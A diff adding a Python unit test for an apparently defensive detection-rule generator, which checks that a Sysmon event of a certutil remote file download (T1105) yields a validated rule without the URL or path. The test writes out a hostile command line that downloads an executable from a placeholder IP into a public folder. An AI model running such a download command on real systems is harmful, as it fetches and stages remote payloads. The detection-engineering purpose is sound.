@@ -221,3 +221,14 @@ def test_the_lineage_rule_matches_wmi_children_only():
     assert not rule_matches(rule, {"ParentImage": WMI, "Image": "C:\\Windows\\System32\\notepad.exe"})
     assert not rule_matches(rule, {"ParentImage": "C:\\Windows\\System32\\svchost.exe", "Image": PS})
 
+
+def test_certutil_download_becomes_a_rule_without_the_url():
+    url = "http://198.51.100.7/a.exe"
+    out = _run([_sysmon(1, Image="C:\\Windows\\System32\\certutil.exe", CommandLine=f"certutil -urlcache -split -f {url} C:\\Users\\Public\\a.exe",
+                        ParentImage="C:\\Windows\\System32\\cmd.exe")])
+    c = next(c for c in out["candidates"] if c["technique_id"] == "T1105")
+    assert c["state"] == "VALIDATED" and all(t["passed"] for t in c["tests"])
+    detection = yaml.safe_dump(c["rule"]["detection"]).lower()
+    assert "198.51.100.7" not in detection and "public" not in detection and "carol" not in detection
+    assert c["false_positive_assessment"]["band"] == "LOWER_RISK_UNMEASURED"
+    assert not rule_matches(c["rule"], {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache * delete"})
